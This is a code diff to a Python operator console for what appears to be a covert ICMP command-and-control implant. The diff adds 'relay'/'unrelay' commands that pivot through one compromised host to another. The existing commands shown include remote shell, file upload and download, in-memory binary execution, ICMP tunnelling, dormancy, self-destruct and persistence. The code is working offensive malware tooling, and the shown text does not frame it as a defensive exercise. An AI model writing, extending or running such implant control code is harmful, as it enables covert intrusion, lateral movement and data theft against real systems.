@@ -69,6 +69,8 @@ VERB_CMD_MEMEXEC  = ord('M')
 VERB_CMD_TUNNEL   = ord('T')
 VERB_CMD_FORWARD  = ord('F')
 VERB_CMD_TCLOSE   = ord('C')
+VERB_CMD_RELAY    = ord('Y')
+VERB_CMD_UNRELAY  = ord('Z')
 
 VERB_RPL_ACK  = 0x80
 VERB_RPL_DATA = 0x81
@@ -255,6 +257,9 @@ class Console:
         self.stego_id = stego_id_from_key(key)
         self._dormant = False
         self._session_key = None
+        self._relay_active = False
+        self._relay_prev_id = None
+        self._relay_prev_session = None
 
     # ── Crypto dispatch ──
 
@@ -674,12 +679,52 @@ class Console:
             srv.close()
             _info("Tunnel closed")
 
+    def do_relay(self, target_ip: str) -> None:
+        if self.mode != "fast":
+            _err("Relay requires fast mode"); return
+        if self._relay_active:
+            _err("Relay already active (unrelay first)"); return
+        if not self.send_chunks(target_ip.encode()):
+            _err("Send target failed"); return
+        payload = self._encrypt(build_frame(VERB_CMD_RELAY))
+        reply = self._fast_send_recv(payload)
+        self.seq += 1
+        if reply is None:
+            _err("Relay: no reply"); return
+        pt = self._decrypt(reply)
+        if pt is None or pt[0] != VERB_RPL_ACK or pt[1] < 2:
+            _err("Relay setup failed"); return
+        relay_id = (pt[2] << 8) | pt[3]
+        self._relay_prev_id = self.icmp_id
+        self._relay_prev_session = self._session_key
+        self.icmp_id = relay_id
+        self._session_key = None
+        self._relay_active = True
+        _ok(f"Relay active -> {target_ip} (id=0x{relay_id:04x})")
+        _info("Running ECDH handshake with relay target...")
+        self.handshake()
+
+    def do_unrelay(self) -> None:
+        if not self._relay_active:
+            _err("No relay active"); return
+        self.icmp_id = self._relay_prev_id
+        self._session_key = self._relay_prev_session
+        self._relay_active = False
+        self._relay_prev_id = None
+        self._relay_prev_session = None
+        payload = self._encrypt(build_frame(VERB_CMD_UNRELAY))
+        self._fast_send_recv(payload)
+        self.seq += 1
+        _ok("Relay stopped")
+
     # ── Status line ──
 
     def _status(self) -> str:
         mode_tag = f"ghost:0x{self.stego_id:04x}" if self.mode == "ghost" else "fast"
         if self._session_key:
             mode_tag += "+ecdh"
+        if self._relay_active:
+            mode_tag += "+relay"
         state = f"{C.RED}dormant{C.R}" if self._dormant else f"{C.GRN}active{C.R}"
         return f"{C.DIM}[{C.R}{self.target} {C.DIM}|{C.R} {mode_tag} {C.DIM}|{C.R} {state} {C.DIM}| seq:{self.seq}]{C.R}"
 
@@ -694,8 +739,9 @@ class Console:
 
         try:
             import readline
-            CMDS = ['upload', 'download', 'memexec', 'tunnel', 'sleep', 'wake',
-                     'exit', 'quit', 'help', 'sysinfo', 'selfdestruct', 'persist']
+            CMDS = ['upload', 'download', 'memexec', 'tunnel', 'relay', 'unrelay',
+                     'sleep', 'wake', 'exit', 'quit', 'help', 'sysinfo',
+                     'selfdestruct', 'persist']
             def _completer(text, state):
                 matches = [c + ' ' for c in CMDS if c.startswith(text)]
                 return matches[state] if state < len(matches) else None
@@ -762,6 +808,14 @@ class Console:
                         self.do_tunnel(parts[1], int(parts[2]))
                     except ValueError:
                         _err("Invalid port")
+            elif cmd.startswith("relay "):
+                parts = cmd.split()
+                if len(parts) != 2:
+                    print("  Usage: relay <target_ip>")
+                else:
+                    self.do_relay(parts[1])
+            elif cmd == "unrelay":
+                self.do_unrelay()
             elif cmd == "help":
                 print(f"  {C.B}Shell{C.R}")
                 print(f"    {C.CYN}<command>{C.R}                  Execute shell command")
@@ -771,6 +825,9 @@ class Console:
                 print(f"    {C.CYN}download <remote> <local>{C.R} Download file from target")
                 print(f"    {C.CYN}memexec <local_binary>{C.R}    Execute binary in-memory (no disk)")
                 print(f"    {C.CYN}tunnel <h:p> <lport>{C.R}     TCP relay via ICMP (fast mode)")
+                print(f"  {C.B}Mesh{C.R}")
+                print(f"    {C.CYN}relay <target_ip>{C.R}         Relay through this implant to target")
+                print(f"    {C.CYN}unrelay{C.R}                   Stop relay, return to direct control")
                 print(f"  {C.B}Control{C.R}")
                 print(f"    {C.CYN}sleep{C.R} / {C.CYN}wake{C.R}             Dormant mode toggle")
                 print(f"    {C.CYN}persist on{C.R} / {C.CYN}off{C.R}         Check/remove persistence")
